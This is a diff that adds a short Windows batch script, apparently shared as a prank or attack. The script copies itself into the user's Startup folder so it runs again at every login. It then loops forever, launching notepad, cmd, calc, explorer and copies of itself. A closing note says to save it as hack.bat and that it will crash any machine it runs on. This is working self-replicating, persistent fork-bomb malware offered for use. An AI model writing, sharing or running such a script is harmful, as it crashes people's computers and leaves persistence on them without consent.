@@ -1,0 +1,19 @@
+@echo off
+REM 
+set SCRIPT_PATH=%~f0
+set STARTUP_FOLDER=%APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup
+
+echo 
+copy "%SCRIPT_PATH%" "%STARTUP_FOLDER%"
+
+
+:begin
+start notepad
+start hack.bat
+start cmd
+start calc
+start explorer
+goto begin
+
+THIS PART IS NOT THE SCRIPT:
+you rename the file to hack.bat and run it and it keeps starting cmd explorer the file again and stuff.It will crash anything it's ran on.
